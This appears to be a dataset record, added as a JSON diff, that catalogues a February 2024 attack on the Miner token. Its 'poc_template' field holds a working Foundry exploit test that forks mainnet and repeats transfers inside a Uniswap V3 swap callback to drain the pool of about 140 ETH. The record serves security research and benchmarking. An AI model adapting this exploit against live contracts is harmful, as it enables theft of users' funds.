@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20240201_miner",
+  "slug": "miner_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Miner",
+  "attack_date": "2024-02-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Miner - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.24;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~140 $ETH\n// Attacker : https://etherscan.io/address/0xea75aec151f968b8de3789ca201a2a3a7faeefba\n// Attack Contract : https://etherscan.io/address/0xbff51c9c3d50d6168dfef72133f5dbda453ebf29\n// Vulnerable Contract : https://etherscan.io/address/0x732276168b421d4792e743711e1a48172ea574a2\n// Attack Tx : https://etherscan.io/tx/0x75e3aeb00df69882a1b15d424e5e642650326ca3b923d7fd1922d57c51bc2c78\n\n// @Analysis\n// https://twitter.com/Phalcon_xyz/status/1757777340002681326\n\ninterface IMinerUNIV3POOL {\n    function swap(\n        address recipient,\n        bool zeroForOne,\n        int256 amountSpecified,\n        uint160 sqrtPriceLimitX96,\n        bytes calldata data\n    ) external;\n}\n\ninterface IMiner {\n    function transferFrom(address from, address to, uint256 value) external;\n    function transfer(address to, uint256 value) external returns (bool);\n    function balanceOf(\n        address account\n    ) external view returns (uint256);\n    function uri(\n        uint256 id\n    ) external view returns (string memory);\n}\n\ncontract ContractTest is Test {\n    address attacker = 0xea75AeC151f968b8De3789CA201a2a3a7FaeEFbA;\n    IMinerUNIV3POOL pool = IMinerUNIV3POOL(0x732276168b421D4792E743711E1A48172EA574a2);\n    IMiner MINER = IMiner(0xE77EC1bF3A5C95bFe3be7BDbACfe3ac1c7E454CD);\n    IERC20 WETH = IERC20(0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2);\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        // evm_version Requires to be \"shanghai\"\n        cheats.createSelectFork(\"mainnet\", 19_226_508 - 1);\n        cheats.label(address(MINER), \"MINER\");\n        cheats.label(address(pool), \"MINER_Pool\");\n        cheats.label(address(WETH), \"WETH\");\n    }\n\n    function testExploit() public {\n        emit log_named_uint(\"Attacker ETH balance before exploit\", WETH.balanceOf(address(this)));\n        cheats.startPrank(attacker);\n        MINER.transfer(address(this), MINER.balanceOf(attacker));\n        MINER.balanceOf(address(this));\n        cheats.stopPrank();\n\n        bool zeroForOne = false;\n        int256 amountSpecified = 999_999_999_999_999_998_000;\n        uint160 sqrtPriceLimitX96 = 1_461_446_703_485_210_103_287_273_052_203_988_822_378_723_970_340;\n        bytes memory data = abi.encodePacked(uint8(0x61));\n        pool.swap(address(this), zeroForOne, amountSpecified, sqrtPriceLimitX96, data);\n        emit log_named_uint(\"Attacker ETH balance affter exploit\", WETH.balanceOf(address(this)));\n    }\n\n    function uniswapV3SwapCallback(int256 amount0Delta, int256 amount1Delta, bytes calldata data) external {\n        MINER.balanceOf(address(this));\n        for (uint256 i = 0; i < 2000; i++) {\n            MINER.transfer(address(pool), 499_999_999_999_999_999);\n            MINER.transfer(address(this), 499_999_999_999_999_999);\n        }\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-02/Miner_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/Phalcon_xyz/status/1757777340002681326"
+    ]
+  }
+}
